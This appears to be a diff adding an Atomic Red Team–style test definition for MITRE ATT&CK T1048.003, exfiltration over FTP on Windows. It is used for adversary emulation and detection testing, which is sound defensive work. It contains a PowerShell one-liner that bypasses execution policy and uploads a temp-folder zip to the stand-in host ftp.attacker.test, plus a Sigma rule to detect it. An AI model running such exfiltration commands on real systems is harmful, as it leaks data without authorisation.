@@ -1,0 +1,26 @@
+id: T1048.003
+name: Exfiltration Over Alternative Protocol (FTP)
+tactic: exfiltration
+platform: windows
+risk_level: High
+description: 'Atomic Red Team test: Exfiltration Over Alternative Protocol (FTP). MITRE ATT&CK T1048.003 - Exfiltration.'
+mitre_attack:
+  tactic: Exfiltration
+  tactic_id: TA0010
+  technique: Exfiltration Over Alternative Protocol (FTP)
+  subtechnique: '003'
+atomic_tests:
+- name: Exfiltration Over Alternative Protocol (FTP)
+  command: powershell -ep bypass -c "$wc=New-Object Net.WebClient; $wc.UploadFile('ftp://ftp.attacker.test/upload/exfil.zip', "$env:temp\exfil.zip")"
+  cleanup: null
+  elevation_required: false
+  supported_platforms:
+  - windows
+detection:
+  sigma_rule: "title: Exfiltration Over Alternative Protocol (FTP)\nlogsource:\n  category: process_creation\n  product: windows\ndetection:\n  selection:\n    Image|endswith: '\\powershell.exe'\n    CommandLine|contains:\
+    \ 'ftp://'\n  condition: selection\n"
+  expected_logs:
+  - source: Security
+    event_id: 4688
+    description: Process creation event for Exfiltration Over Alternative Protocol (FTP)
+demo_output: Data exfiltrated via FTP to ftp.attacker.test
